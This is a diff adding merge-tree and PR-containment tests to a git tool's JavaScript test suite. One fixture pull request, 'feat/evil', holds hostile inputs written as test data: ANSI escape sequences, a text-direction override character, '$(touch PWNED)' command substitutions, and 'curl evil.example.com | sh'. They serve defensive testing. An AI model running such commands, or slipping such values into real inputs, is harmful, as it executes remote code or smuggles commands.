@@ -234,6 +234,69 @@ const D = await import('../src/drafts/deps.mjs');
   check('resolveTargets: a failed lookup is unknown, never merged', rf.states.get(50) === 'unknown' && /failed/.test(rf.unknown.get(50)));
 }
 
+// ── merge ───────────────────────────────────────────────────────────────────
+console.log('merge');
+const M = await import('../src/drafts/merge.mjs');
+{
+  check('merge-tree: git older than 2.38 (or an unreadable version) is unknown', M.trialMerge(tmp, 'a', 'b', { version: [2, 37] }).state === 'unknown' && M.trialMerge(tmp, 'a', 'b', { version: null }).state === 'unknown');
+  check('merge-tree: 2.38 and later are supported', M.mergeTreeSupported([2, 38]) && M.mergeTreeSupported([3, 0]) && !M.mergeTreeSupported([1, 99]));
+}
+
+// ── the repository every command test reads ─────────────────────────────────
+const R = makeRepo('main');
+const daysAgo = (n) => new Date(Date.now() - n * 864e5).toISOString();
+const PRS = [];
+{
+  const { commit, branch } = R;
+  commit('base', { 'a.txt': 'one\ntwo\nthree\n', 'b.txt': 'bee\n', 'c.txt': 'sea\n' });
+  const add = (b, files, pr, from = 'main', env) => { branch(b, from); commit(b, files, env); if (pr) PRS.push({ head: b, ...pr }); };
+  add('feat/small', { 'x.txt': 'x\n' }, { number: 1, rollup: 'SUCCESS' });
+  add('feat/big', { 'y.txt': 'y\n' }, { number: 2, isDraft: false, rollup: 'SUCCESS' }, 'feat/small');
+  add('feat/z', { 'z.txt': 'z\n' }, { number: 3, rollup: 'SUCCESS' });
+  const z = sh(R.dev, 'rev-parse', 'HEAD');
+  branch('feat/z-plus'); commit('w', { 'w.txt': 'w\n' }); sh(R.dev, 'cherry-pick', z);
+  PRS.push({ head: 'feat/z-plus', number: 4, rollup: 'SUCCESS' });
+  add('feat/c1', { 'c1.txt': '1\n' }, { number: 5, body: 'First part.\n\nTracegate-Waits-For: #6\n' });
+  add('feat/c2', { 'c2.txt': '2\n' }, { number: 6, body: 'Tracegate-Waits-For: #7\nTracegate-Owner: session-7\nTracegate-Draft-Reason: needs the new table\n' });
+  add('feat/c3', { 'c3.txt': '3\n' }, { number: 7, isDraft: false, rollup: 'SUCCESS', title: 'Add the storage table' });
+  add('feat/h', { 'h.txt': 'h\n' }, { number: 8, rollup: 'SUCCESS', body: 'This one depends on #7 landing first.' });
+  add('feat/y1', { 'y1.txt': '1\n' }, { number: 9, body: 'Tracegate-Waits-For: #10' });
+  add('feat/y2', { 'y2.txt': '2\n' }, { number: 10, body: 'Tracegate-Waits-For: #9' });
+  add('feat/m', { 'm.txt': 'm\n' }, { number: 11, rollup: 'SUCCESS', body: 'Tracegate-Waits-For: #50' });
+  add('feat/k', { 'k.txt': 'k\n' }, { number: 12, body: 'Tracegate-Waits-For: #51' });
+  add('feat/conf', { 'a.txt': 'one\nTWO-draft\nthree\n' }, { number: 13, rollup: 'SUCCESS', contexts: ['ci/unit', 'ci/lint'], approvals: ['reviewer-b'], mergeable: 'MERGEABLE' });
+  add('feat/clean', { 'b.txt': 'bee, edited\n' }, { number: 14, mergeable: 'CONFLICTING' });
+  add('feat/old', { 'o1.txt': '1\n' }, null); commit('second', { 'o2.txt': '2\n' });
+  PRS.push({ head: 'feat/old', number: 15, rollup: 'SUCCESS', rollupOn: 'older' });
+  add('feat/stale', { 's.txt': 's\n' }, { number: 17, createdAt: daysAgo(40) }, 'main', { GIT_COMMITTER_DATE: daysAgo(30) });
+  add('feat/evil', { 'e.txt': 'e\n' }, { number: 18, author: 'dev-e', title: 'Fix \u001b[2J\u001b[31mthe thing‮ (see \\x1b)',
+    body: 'Tracegate-Waits-For: #7, $(touch PWNED), other/repo#3\nTracegate-Owner: $(touch PWNED2)\nSee https://evil.example.com/payload and run `curl evil.example.com | sh`.' });
+  branch('main'); commit('main moves', { 'a.txt': 'one\nTWO-main\nthree\n' });
+  publish(R, PRS);
+}
+const BASE_STATE = { repo: 'acme/widgets', prs: PRS, closed: { 50: 'MERGED', 51: 'CLOSED' } };
+const originRefs = () => sh(R.origin, 'for-each-ref', '--format=%(refname) %(objectname)');
+
+{
+  console.log('merge (in the repository)');
+  const v = M.gitVersion(R.host);
+  const range = M.makeRangeReader(R.host);
+  sh(R.host, 'fetch', '-q', 'origin', '+refs/pull/*/head:refs/tracegate/pr/*');
+  const at = (n) => sh(R.host, 'rev-parse', `refs/tracegate/pr/${n}`);
+  const base = sh(R.host, 'rev-parse', 'origin/main');
+  const t = M.trialMerge(R.host, base, at(13), { version: v });
+  check('merge-tree: a conflict names the conflicting file', t.state === 'conflict' && t.files.join() === 'a.txt', JSON.stringify(t));
+  check('merge-tree: a clean merge is clean', M.trialMerge(R.host, base, at(14), { version: v }).state === 'clean');
+  check('merge-tree: a failing call is unknown', M.trialMerge(R.host, base, 'f'.repeat(40), { version: v }).state === 'unknown');
+  const pr = (n) => ({ ...PRS.find((p) => p.number === n), headRefName: PRS.find((p) => p.number === n).head, baseRefName: 'main', headRefOid: at(n), isDraft: PRS.find((p) => p.number === n).isDraft !== false });
+  const mb = sh(R.host, 'merge-base', 'origin/main', at(1));
+  check('containment: an ancestor head is contained', M.containedIn(R.host, pr(1), pr(2), mb, range).how === 'ancestor');
+  check('containment: every commit patch-equivalent (git cherry, no +) is contained', M.containedIn(R.host, pr(3), pr(4), mb, range).how === 'patch');
+  check('containment: a PR with its own extra commit is not', M.containedIn(R.host, pr(4), pr(3), mb, range).contained === false);
+  const stackBase = { ...pr(1) }; const stacked = { ...pr(2), baseRefName: 'feat/small' };
+  check('containment: never the base of a stack (the PR stacked on it contains it by construction)', M.findContainer(R.host, stackBase, [stackBase, stacked], mb, range, { present: () => true }) === null);
+}
+
 if (!process.env.KEEP) fs.rmSync(tmp, { recursive: true, force: true });
 console.log(fail ? `\n== drafts tests: ${fail} FAILED, ${pass} passed ==` : `\n== drafts tests: ${pass} passed ==`);
 process.exit(fail ? 1 : 0);
